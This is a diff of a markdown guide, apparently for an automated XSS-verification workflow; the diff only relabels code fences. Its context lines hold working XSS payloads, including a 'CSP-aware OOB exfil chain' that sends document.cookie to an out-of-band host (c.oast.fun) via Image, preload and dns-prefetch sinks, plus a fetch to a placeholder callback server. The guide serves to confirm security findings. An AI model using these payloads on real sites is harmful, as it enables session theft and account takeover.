@@ -60,7 +60,7 @@ JS execution is absent. If your first detection method shows no fire, you
 MUST attempt the next two tiers before reporting `BROWSER_REJECTED`.
 Order:
 
-```
+```text
 Tier 1 dialog hooks (alert/prompt/confirm pre-load)
   → if no fire → Tier 4 DOM marker (document.title='XSS-MARKER')
   → if no fire → Tier 6 OOB callback (fetch / sendBeacon / Image / preload-link)
@@ -92,7 +92,7 @@ TAB=$(curl -sS -X POST http://localhost:9377/tabs \
 **Method B: DOM marker (most reliable)**
 Replace the finding's payload with one that writes a visible DOM element:
 
-```
+```text
 Original:  <img src=x onerror=alert(1)>
 Verified:  <img src=x onerror="document.body.appendChild(Object.assign(document.createElement('div'),{id:'xss-verified',textContent:'XSS-FIRED'}))">
 ```
@@ -102,7 +102,7 @@ Then check the snapshot for `XSS-FIRED` text.
 **Method C: Fetch callback**
 If you have an OOB callback server:
 
-```
+```text
 <img src=x onerror="fetch('https://YOUR_OOB_SERVER/xss-verify')">
 ```
 
@@ -111,7 +111,7 @@ Confirm with callback receipt.
 **Method D: CSP-aware OOB exfil chain (use when connect-src blocks fetch)**
 Resource-typed sinks usually escape `connect-src` filtering:
 
-```
+```text
 <img src=x onerror="new Image().src='//c.oast.fun/?'+btoa(document.cookie)">
 <img src=x onerror="document.head.append(Object.assign(document.createElement('link'),{rel:'preload',href:'//c.oast.fun/?'+document.cookie,as:'image'}))">
 <img src=x onerror="document.head.append(Object.assign(document.createElement('link'),{rel:'dns-prefetch',href:'//'+btoa(document.cookie)+'.oast.fun'}))">
